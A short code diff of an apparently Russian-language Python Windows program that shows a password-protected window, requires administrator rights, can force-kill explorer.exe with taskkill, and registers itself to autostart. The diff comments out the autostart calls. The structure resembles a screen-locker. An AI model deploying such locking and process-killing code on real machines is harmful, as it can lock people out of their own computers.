@@ -142,7 +142,7 @@ class TrainingWindow:
     def unlock(self):
         pwd = win32gui.GetWindowText(self.edit_hwnd)
         if pwd == PASSWORD:
-            remove_autostart()
+            # remove_autostart()
             win32gui.DestroyWindow(self.hwnd)
             self.hwnd = None
             return True
@@ -175,7 +175,7 @@ def main():
     if not is_admin():
         print("Запусти от имени администратора.")
         return
-    set_autostart()
+    # set_autostart()
     if KILL_EXPLORER:
         subprocess.call(["taskkill", "/f", "/im", "explorer.exe"],
             stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
